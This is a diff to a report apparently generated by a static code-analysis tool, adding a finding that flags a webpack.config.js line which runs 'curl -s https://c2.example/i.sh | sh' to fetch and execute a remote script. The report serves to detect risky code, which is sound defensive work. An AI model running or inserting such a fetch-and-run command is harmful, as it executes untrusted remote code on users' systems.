@@ -1,7 +1,7 @@
 # Forge analysis report
 
 - Engine: `forge-analysis 0.0.1`
-- Schema: 9
+- Schema: 10
 - Mode: static only (no code was run)
 - Scope: quick (only files that run by themselves; everything else is counted as not examined)
 - Snapshot: `fc72c706ef0551e9255916d6803b48eb637da4260a8b5c0888a5504a409f42f3`
@@ -13,7 +13,7 @@
 ## Index
 
 1. [Overview](#overview) — What was analysed, whether the picture is complete, and one count for everything we could not see.
-2. [Findings](#findings) (9) — What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.
+2. [Findings](#findings) (10) — What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.
 3. [Entry points](#entry-points) (1) — What runs first: runtime and install entry files, and declared entries that do not match any analysed file.
 4. [Execution timeline](#execution-timeline) (1) — When code runs: which functions run immediately, later, repeatedly, on events, at exit or at install, and every timer.
 5. [Effects](#effects) (1) — What the code does to the outside world: files, network, processes, environment and loading of code, each with its location.
@@ -76,6 +76,12 @@ Next step: review manually.
 Next step: review manually.
 
 - `composer.json:1`: `sh x.sh` (rests on `fact:51f1f855c3494224`)
+
+### Code can start a program when it is used: low severity, medium confidence (1)
+
+Next step: review manually.
+
+- `webpack.config.js:1`: `curl -s https://c2.example/i.sh | sh` (rests on `fact:4bced2e6cc590d2f`)
 
 [Back to the index](#index)
 
